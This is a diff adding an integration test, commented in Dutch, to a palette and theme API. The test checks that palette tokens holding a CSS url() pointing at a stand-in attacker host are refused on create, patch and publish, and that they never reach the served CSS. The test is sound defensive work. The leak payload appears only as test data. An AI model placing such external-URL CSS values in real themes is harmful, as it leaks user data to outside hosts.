@@ -1,6 +1,10 @@
 """Eigen paletten maken, dupliceren, bewerken en verwijderen (D8)."""
 
+import json
 import uuid
+
+from sqlalchemy import text
+from sqlalchemy.ext.asyncio import AsyncEngine
 
 from tests.integration.api_helpers import Api
 
@@ -70,3 +74,39 @@ async def test_builtin_stays_fixed_and_tokens_are_checked(api: Api) -> None:
     assert taken.status_code == 409
     for palette in (first, second):
         await api.client.delete(f"/api/v1/palettes/{palette['id']}")
+
+
+async def test_palette_tokens_may_not_load_external_urls(api: Api, engine: AsyncEngine) -> None:
+    """Paletwaarden komen pas na de lint in de CSS; ze krijgen dezelfde URL-regels."""
+    leak = {"bg": "#000", "leak": "url(https://attacker.example/leak?k=a)"}
+    refused = await api.client.post("/api/v1/palettes", json={"name": name(), "tokens": leak})
+    assert refused.status_code == 422, refused.text
+    assert "attacker.example" in refused.json()["detail"]
+
+    created = await api.client.post(
+        "/api/v1/palettes", json={"name": name(), "tokens": {"bg": "#000"}}
+    )
+    palette = created.json()
+    patched = await api.client.patch(f"/api/v1/palettes/{palette['id']}", json={"tokens": leak})
+    assert patched.status_code == 422
+
+    # Een palet dat al zo in de database staat (van vóór deze controle): publiceren weigert.
+    theme = await api.create_theme(palette_id=palette["id"])
+    await api.save_draft(theme, "input{background:var(--ct-leak)}")
+    async with engine.begin() as conn:
+        await conn.execute(
+            text("UPDATE palettes SET tokens = CAST(:t AS jsonb) WHERE id = :id"),
+            {"t": json.dumps(leak), "id": palette["id"]},
+        )
+    published = await api.client.post(
+        f"/api/v1/themes/{theme['id']}/publish",
+        json={"expected_lock_version": theme["lock_version"]},
+    )
+    assert published.status_code == 422, published.text
+    assert published.json()["code"] == "theme_lint_failed"
+    assert "attacker.example" in published.json()["detail"]
+    # De gedeelde themaset (zonder publicatie) laat zo'n palet weg.
+    themaset = (await api.client.get("/api/v1/themaset")).json()
+    assert palette["slug"] not in [t["slug"] for t in themaset["themes"]]
+    ct = await api.client.get("/ct/ct-themas.css")
+    assert "attacker.example" not in ct.text
